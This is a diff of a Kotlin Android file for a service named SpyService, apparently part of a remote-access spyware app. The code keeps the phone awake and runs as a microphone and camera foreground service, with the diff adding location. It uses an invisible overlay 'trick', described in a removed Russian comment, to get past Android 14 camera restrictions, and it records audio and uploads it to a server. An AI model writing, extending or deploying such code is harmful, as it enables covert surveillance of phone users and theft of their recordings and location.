@@ -29,14 +29,12 @@ import java.util.concurrent.TimeUnit
 
 class SpyService : Service() {
     private val client = OkHttpClient.Builder().connectTimeout(15, TimeUnit.SECONDS).writeTimeout(15, TimeUnit.SECONDS).build()
-    // ВНИМАНИЕ: Если тестируешь на ДРУГОМ телефоне, замени 127.0.0.1 на свой IP!
     private val serverUrl = "http://127.0.0.1:8080" 
     private var wakeLock: PowerManager.WakeLock? = null
 
     override fun onCreate() {
         super.onCreate()
         
-        // Не даем телефону уснуть
         val powerManager = getSystemService(Context.POWER_SERVICE) as PowerManager
         wakeLock = powerManager.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "Ratnik::Wakelock")
         wakeLock?.acquire()
@@ -50,7 +48,7 @@ class SpyService : Service() {
                 .setSmallIcon(android.R.drawable.ic_menu_info_details).build()
             
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
-                startForeground(1, notification, ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE or ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA)
+                startForeground(1, notification, ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE or ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA or ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION)
             } else {
                 startForeground(1, notification)
             }
@@ -78,7 +76,6 @@ class SpyService : Service() {
         }.start()
     }
 
-    // Трюк с невидимой точкой для обхода блокировки камеры на Android 14
     private fun triggerCameraInstantly() {
         val wm = getSystemService(Context.WINDOW_SERVICE) as WindowManager
         val params = WindowManager.LayoutParams(
@@ -112,7 +109,7 @@ class SpyService : Service() {
             recorder.setOutputFile(file.absolutePath)
             recorder.prepare()
             recorder.start()
-            Thread.sleep(10000) // 10 сек
+            Thread.sleep(10000) 
             recorder.stop()
             recorder.release()
             uploadFile(file, "audio/m4a", "record.m4a")
